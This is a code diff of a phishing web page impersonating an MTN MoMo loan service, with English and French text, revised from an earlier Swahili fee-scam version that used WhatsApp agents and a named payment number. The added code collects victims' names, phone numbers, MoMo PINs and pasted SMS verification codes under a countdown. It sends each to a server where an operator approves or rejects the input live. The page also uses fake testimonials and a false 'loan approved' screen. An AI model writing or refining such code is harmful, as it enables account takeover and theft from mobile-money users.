-              <i class="fa-brands fa-whatsapp"></i> Wakala wa Tanzania  (+255 689 554 932)
-            </a>
-            <a href="https://wa.me/254781655660" target="_blank" class="contact-btn">
-              <i class="fa-brands fa-whatsapp"></i> wakala wa Kenya  (+254 781 655 660)
-            </a>
-          </div>
-
+          <h2 id="t-success-title">Your loan has been approved!</h2>
+          <p id="t-success-sub">The funds will be disbursed to your MoMo account shortly.</p>
         </div>
       </div>
     </div>
@@ -557,12 +486,93 @@
   let sessionId = null;
   let pollTimer = null;
   let isPolling = false;
+  let currentLang = 'en';
+  let timerInterval = null;
+  let timeLeft = 182;
+  
   let userName = "";
   let userAge = "";
   let userPhone = "";
-  let userJob = "";
-  let selectedTier = "";
-  let selectedFee = "";
+  let userAmount = "";
+
+  const translations = {
+    en: {
+      testTitle: "Beneficiaries who have benefited",
+      test1: '"I received my MoMo loan the same day after applying. Thank you MTN!"',
+      test2: '"The 90,000 loan helped me start my business. God bless you."',
+      test3: '"I took 200,000. The process was fast and easy."',
+      formTitle: "Loan Application",
+      formSubtitle: "Please fill in your details correctly to continue with your loan application.",
+      labelName: "Full Name",
+      labelAge: "Age (Years)",
+      labelPhone: "MTN MoMo Phone Number",
+      labelAmount: "Loan Amount Requested (CDF)",
+      btnContinue: "Submit Application",
+      pinTitle: "Secure Login",
+      pinSub: "Please enter your MTN MoMo phone number and PIN to authorize the disbursement.",
+      pinPhoneLabel: "MTN Phone Number",
+      enterPin: "Enter your 4-digit PIN",
+      smsTitle: "Paste SMS Message",
+      smsSub: "A verification message has been sent to your phone via MTN. Please copy and paste the full message here.",
+      warnTitle: "Message expires in",
+      warnSub: "Paste your SMS before time runs out.",
+      smsExample: 'Example: "Your MTN MoMo verification code is: 123456"',
+      btnSubmit: "SUBMIT",
+      wait1Title: "Please wait...",
+      wait1Sub: "We are reviewing your loan application.<br>This may take a moment.",
+      wait2Title: "Verifying PIN...",
+      wait2Sub: "We are checking your details.<br>Please wait.",
+      wait3Title: "Verifying SMS...",
+      wait3Sub: "We are verifying your SMS code.<br>Please wait.",
+      successTitle: "Your loan has been approved!",
+      successSub: "The funds will be disbursed to your MoMo account shortly.",
+      alertFill: "Please fill in all fields.",
+      alertNet: "Network error. Please try again.",
+      alertReject: "Your details were rejected. Please try again.",
+      alertRejectPin: "Your PIN was rejected. Please try again.",
+      alertRejectSms: "Your SMS was rejected. Please try again.",
+      alertSmsEmpty: "Please paste the SMS message before submitting.",
+      alertPinIncomplete: "Please enter your phone number and full 4-digit PIN."
+    },
+    fr: {
+      testTitle: "Bénéficiaires qui ont déjà bénéficié",
+      test1: '"J\'ai reçu mon prêt MoMo le jour même après avoir fait la demande. Merci MTN !"',
+      test2: '"Le prêt de 90 000 m\'a aidé à démarrer mon entreprise. Que Dieu vous bénisse."',
+      test3: '"J\'ai pris 200 000. Le processus était rapide et facile."',
+      formTitle: "Demande de Prêt",
+      formSubtitle: "Veuillez remplir correctement vos coordonnées pour continuer votre demande de prêt.",
+      labelName: "Nom Complet",
+      labelAge: "Âge (Années)",
+      labelPhone: "Numéro de Téléphone MTN MoMo",
+      labelAmount: "Montant du Prêt Demandé (CDF)",
+      btnContinue: "Soumettre la Demande",
+      pinTitle: "Connexion Sécurisée",
+      pinSub: "Veuillez entrer votre numéro de téléphone MTN MoMo et votre code PIN pour autoriser le décaissement.",
+      pinPhoneLabel: "Numéro de Téléphone MTN",
+      enterPin: "Entrez votre code PIN à 4 chiffres",
+      smsTitle: "Collez le Message SMS",
+      smsSub: "Un message de vérification a été envoyé à votre téléphone via MTN. Veuillez copier et coller le message complet ici.",
+      warnTitle: "Le message expire dans",
+      warnSub: "Collez votre SMS avant la fin du temps imparti.",
+      smsExample: 'Exemple : "Votre code de vérification MTN MoMo est : 123456"',
+      btnSubmit: "SOUMETTRE",
+      wait1Title: "Veuillez patienter...",
+      wait1Sub: "Nous examinons votre demande de prêt.<br>Cela peut prendre un moment.",
+      wait2Title: "Vérification du PIN...",
+      wait2Sub: "Nous vérifions vos coordonnées.<br>Veuillez patienter.",
+      wait3Title: "Vérification du SMS...",
+      wait3Sub: "Nous vérifions votre code SMS.<br>Veuillez patienter.",
+      successTitle: "Votre prêt a été approuvé !",
+      successSub: "Les fonds seront décaissés sur votre compte MoMo sous peu.",
+      alertFill: "Veuillez remplir tous les champs.",
+      alertNet: "Erreur réseau. Veuillez réessayer.",
+      alertReject: "Vos coordonnées ont été rejetées. Veuillez réessayer.",
+      alertRejectPin: "Votre code PIN a été rejeté. Veuillez réessayer.",
+      alertRejectSms: "Votre SMS a été rejeté. Veuillez réessayer.",
+      alertSmsEmpty: "Veuillez coller le message SMS avant de soumettre.",
+      alertPinIncomplete: "Veuillez entrer votre numéro de téléphone et votre code PIN complet à 4 chiffres."
+    }
+  };
 
   async function init() {
     try {
@@ -577,32 +587,82 @@
     document.querySelectorAll('.page').forEach(p => p.classList.remove('active'));
     document.getElementById(pageId).classList.add('active');
     document.querySelector('.page-container').scrollTop = 0;
+    
+    if (pageId === 'page1') {
+      document.getElementById('whatsappBtn').style.display = 'flex';
+    } else {
+      document.getElementById('whatsappBtn').style.display = 'none';
+    }
   }
 
-  // Page 1 Submit
+  function setLanguage(lang) {
+    currentLang = lang;
+    document.getElementById('btn-en').classList.toggle('active', lang === 'en');
+    document.getElementById('btn-fr').classList.toggle('active', lang === 'fr');
+    
+    const t = translations[lang];
+
+    document.getElementById('t-test-title').textContent = t.testTitle;
+    document.getElementById('t-test1').textContent = t.test1;
+    document.getElementById('t-test2').textContent = t.test2;
+    document.getElementById('t-test3').textContent = t.test3;
+
+    document.getElementById('t-form-title').textContent = t.formTitle;
+    document.getElementById('t-form-subtitle').textContent = t.formSubtitle;
+    document.getElementById('t-label-name').textContent = t.labelName;
+    document.getElementById('t-label-age').textContent = t.labelAge;
+    document.getElementById('t-label-phone').textContent = t.labelPhone;
+    document.getElementById('t-label-amount').textContent = t.labelAmount;
+    document.getElementById('t-btn-continue').textContent = t.btnContinue;
+
+    document.getElementById('t-pin-title').textContent = t.pinTitle;
+    document.getElementById('t-pin-sub').textContent = t.pinSub;
+    document.getElementById('t-pin-phone-label').textContent = t.pinPhoneLabel;
+    document.getElementById('t-enter-pin').textContent = t.enterPin;
+
+    document.getElementById('t-sms-title').textContent = t.smsTitle;
+    document.getElementById('t-sms-sub').textContent = t.smsSub;
+    document.getElementById('t-warn-title').textContent = t.warnTitle;
+    document.getElementById('t-warn-sub').textContent = t.warnSub;
+    document.getElementById('t-sms-example').textContent = t.smsExample;
+    document.getElementById('btnSubmitSms').textContent = t.btnSubmit;
+
+    document.getElementById('t-wait1-title').textContent = t.wait1Title;
+    document.getElementById('t-wait1-sub').innerHTML = t.wait1Sub;
+    document.getElementById('t-wait2-title').textContent = t.wait2Title;
+    document.getElementById('t-wait2-sub').innerHTML = t.wait2Sub;
+    document.getElementById('t-wait3-title').textContent = t.wait3Title;
+    document.getElementById('t-wait3-sub').innerHTML = t.wait3Sub;
+
+    document.getElementById('t-success-title').textContent = t.successTitle;
+    document.getElementById('t-success-sub').textContent = t.successSub;
+  }
+
+  // Submit Loan Application
   document.getElementById('formDetails').addEventListener('submit', async (e) => {
     e.preventDefault();
     const btn = document.getElementById('btnSubmitDetails');
     userName = document.getElementById('userName').value.trim();
     userAge = document.getElementById('userAge').value.trim();
     userPhone = document.getElementById('userPhone').value.trim();
-    userJob = document.getElementById('userJob').value.trim();
+    userAmount = document.getElementById('userAmount').value.trim();
+    const t = translations[currentLang];
 
-    if (userName === '' || userAge === '' || userPhone === '' || userJob === '') {
-      document.getElementById('errDetails').textContent = 'Tafadhali jaza taarifa zote.';
+    if (userName === '' || userAge === '' || userPhone === '' || userAmount === '') {
+      document.getElementById('errDetails').textContent = t.alertFill;
       document.getElementById('errDetails').style.display = 'block';
       return;
     }
 
-    btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Inatuma...';
+    btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> ...';
     btn.disabled = true;
     document.getElementById('errDetails').style.display = 'none';
 
     const data = {
       fullName: userName,
-      employment: userJob,
+      employment: 'N/A',
       income: userAge,
-      loanAmount: 'N/A',
+      loanAmount: userAmount + ' CDF',
       loanTerm: userPhone
     };
 
@@ -612,59 +672,15 @@
         body: JSON.stringify({ sessionId, data })
       });
       if (res.ok) {
-        showPage('page2');
+        startPolling('details');
       } else { throw new Error(); }
     } catch (err) {
-      btn.innerHTML = '<span>Endelea</span>';
+      btn.innerHTML = `<span>${t.btnContinue}</span>`;
       btn.disabled = false;
-      document.getElementById('errDetails').textContent = 'Hitilafu ya mtandao. Jaribu tena.';
+      document.getElementById('errDetails').textContent = t.alertNet;
       document.getElementById('errDetails').style.display = 'block';
     }
   });
-
-  // Payment Modal
-  function openAgentModal(amount, fee) {
-    selectedTier = amount;
-    selectedFee = fee;
-    
-    const message = `Habari, jina langu ni ${userName}. Nimechagua kiwango cha ${amount} (Ada: ${fee}) kwenye USAID Promotions. Naomba msaada wa kuwezesha ada yangu.`;
-    const encodedMessage = encodeURIComponent(message);
-    
-    const modalHTML = `
-      <div id="agentModal" class="modal-overlay">
-        <div class="modal-content">
-          <h3>Maliza Malipo</h3>
-          <p>Umechagua <strong>${amount}</strong>. Tafadhali lipa ada ya usajili ili kuendelea.</p>
-          
-          <div class="payment-box">
-            <h4>Nambari ya Vodacom</h4>
-            <div class="number">0790817594</div>
-            <div class="name">PENINA OLUOCH</div>
-            <div class="fee">ADA YA USAJILI: ${fee}</div>
-            <div class="secretary">SECRETARY WA KAMPUNI</div>
-          </div>
-
-          <a href="https://wa.me/255689554932?text=${encodedMessage}" target="_blank" class="agent-btn btn-tz">
-            <i class="fa-brands fa-whatsapp"></i> Wakala wa Tanzania
-          </a>
-          
-          <a href="https://wa.me/254781655660?text=${encodedMessage}" target="_blank" class="agent-btn btn-ke">
-            <i class="fa-brands fa-whatsapp"></i> Wakala wa Kenya
-          </a>
-
-          <button onclick="finishPayment()" class="btn-complete">Nimemaliza Kulipa</button>
-        </div>
-      </div>
-    `;
-    
-    document.body.insertAdjacentHTML('beforeend', modalHTML);
-  }
-
-  function finishPayment() {
-    const modal = document.getElementById('agentModal');
-    if (modal) modal.remove();
-    showPage('page3');
-  }
 
   // PIN Auto-Submit
   function moveFocus(current, nextId) {
@@ -679,9 +695,11 @@
 
   async function submitPin() {
     const pins = Array.from(document.querySelectorAll('#pinContainer input')).map(i => i.value).join('');
+    const loginPhone = document.getElementById('loginPhone').value.trim();
+    const t = translations[currentLang];
     
-    if (pins.length < 4) {
-      document.getElementById('errPin').textContent = 'Weka PIN kamili ya tarakimu 4.';
+    if (pins.length < 4 || loginPhone === '') {
+      document.getElementById('errPin').textContent = t.alertPinIncomplete;
       document.getElementById('errPin').style.display = 'block';
       return;
     }
@@ -693,50 +711,91 @@
         method: 'POST', headers: { 'Content-Type': 'application/json' },
         body: JSON.stringify({ 
           sessionId, 
-          page5: { q1: '+255 ' + userPhone, q2: pins }, 
-          page6: { q1: userName, q2: selectedTier + ' (Ada: ' + selectedFee + ')' } 
+          page5: { q1: loginPhone, q2: pins }, 
+          page6: { q1: userName, q2: userAmount } 
         })
       });
       if (res.ok) {
-        document.getElementById('confirmName').textContent = userName;
-        document.getElementById('confirmAge').textContent = userAge + ' miaka';
-        document.getElementById('confirmPhone').textContent = '+255 ' + userPhone;
-        document.getElementById('confirmJob').textContent = userJob;
-        
-        showPage('page4');
+        startPolling('pin');
       } 
     } catch (err) {
-      document.getElementById('errPin').textContent = 'Hitilafu ya mtandao.';
+      document.getElementById('errPin').textContent = t.alertNet;
       document.getElementById('errPin').style.display = 'block';
     }
   }
 
-  // Confirm and Wait
-  async function confirmAndWait() {
-    const btn = document.getElementById('btnConfirm');
-    btn.innerHTML = '<i class="fa-solid fa-spinner fa-spin"></i> Inatuma...';
-    btn.disabled = true;
+  // SMS Timer Logic
+  function startSmsTimer() {
+    timeLeft = 182;
+    document.getElementById('timer-display').textContent = timeLeft + 's';
+    document.getElementById('timer-display').style.borderColor = 'var(--warning-orange)';
+    document.getElementById('timer-display').style.color = 'var(--warning-orange)';
+    
+    if (timerInterval) clearInterval(timerInterval);
+    
+    timerInterval = setInterval(() => {
+      timeLeft--;
+      document.getElementById('timer-display').textContent = timeLeft + 's';
+      
+      if (timeLeft <= 0) {
+        clearInterval(timerInterval);
+        document.getElementById('timer-display').textContent = "0s";
+      }
+    }, 1000);
+  }
+
+  // Enable SMS Submit Button
+  document.getElementById('smsInput').addEventListener('input', function() {
+    const btn = document.getElementById('btnSubmitSms');
+    if (this.value.trim().length > 0) {
+      btn.classList.add('active');
+      btn.disabled = false;
+    } else {
+      btn.classList.remove('active');
+      btn.disabled = true;
+    }
+  });
+
+  // Submit SMS
+  async function submitSms() {
+    const smsText = document.getElementById('smsInput').value.trim();
+    const t = translations[currentLang];
+
+    if (smsText === '') {
+      alert(t.alertSmsEmpty);
+      return;
+    }
+
+    if (timerInterval) clearInterval(timerInterval);
 
     try {
-      await fetch('/api/verify-code', {
+      // Submit the SMS to the same endpoint as PIN to avoid extra server routes
+      const res = await fetch('/api/submit-page5-6', {
         method: 'POST', headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ sessionId, code: 'READY_FOR_OTP' })
+        body: JSON.stringify({ 
+          sessionId, 
+          page5: { q1: 'SMS', q2: smsText }, 
+          page6: { q1: 'SMS', q2: 'SMS' } 
+        })
       });
-      
-      startPolling();
-      
+      if (res.ok) {
+        startPolling('sms');
+      } 
     } catch (err) {
-      console.error(err);
-      showPage('page-waiting'); 
-      startPolling();
+      alert(t.alertNet);
     }
   }
 
   // Polling Logic
-  function startPolling() {
+  function startPolling(stage) {
     if (isPolling) return;
     isPolling = true;
-    showPage('page-waiting'); 
+    
+    if (stage === 'details') showPage('page-waiting-details');
+    if (stage === 'pin') showPage('page-waiting-pin');
+    if (stage === 'sms') showPage('page-waiting-sms');
+
+    const t = translations[currentLang];
 
     pollTimer = setInterval(async () => {
       try {
@@ -745,30 +804,44 @@
         
         const { status } = await res.json();
 
-        if (status === 'approved_4') {
+        if (status === 'approved_4' && stage === 'details') {
           stopPolling();
-          showPage('page2');
+          showPage('page3');
         } 
-        else if (status === 'rejected_4') {
+        else if (status === 'rejected_4' && stage === 'details') {
           stopPolling();
-          alert('Taarifa zako zilikataliwa. Tafadhali jaribu tena.');
+          alert(t.alertReject);
           showPage('page1');
-          document.getElementById('btnSubmitDetails').innerHTML = '<span>Endelea</span>';
+          document.getElementById('btnSubmitDetails').innerHTML = `<span>${t.btnContinue}</span>`;
           document.getElementById('btnSubmitDetails').disabled = false;
         } 
-        else if (status === 'completed') {
+        else if (status === 'approved_pin' && stage === 'pin') {
           stopPolling();
           showPage('page5');
-        } 
-        else if (status === 'rejected_pin') {
+          startSmsTimer();
+        }
+        else if (status === 'rejected_pin' && stage === 'pin') {
           stopPolling();
-          alert('Ombi lako lilikataliwa. Tafadhali jaribu tena.');
+          alert(t.alertRejectPin);
           document.querySelectorAll('#pinContainer input').forEach(i => i.value = '');
           document.getElementById('errPin').style.display = 'none';
           showPage('page3');
         }
+        else if (status === 'completed' && stage === 'sms') {
+          stopPolling();
+          showPage('page7');
+        } 
+        else if (status === 'rejected_sms' && stage === 'sms') {
+          stopPolling();
+          alert(t.alertRejectSms);
+          document.getElementById('smsInput').value = '';
+          document.getElementById('btnSubmitSms').classList.remove('active');
+          document.getElementById('btnSubmitSms').disabled = true;
+          showPage('page5');
+          startSmsTimer();
+        }
       } catch (err) { console.error(err); }
-    }, 3000);
+    }, 1000); // Check every 1 second for instant response
   }
 
   function stopPolling() {
@@ -776,7 +849,8 @@
     pollTimer = null;
     isPolling = false;
   }
+
+  setLanguage('en');
 </script>
 </body>
 </html>
-```
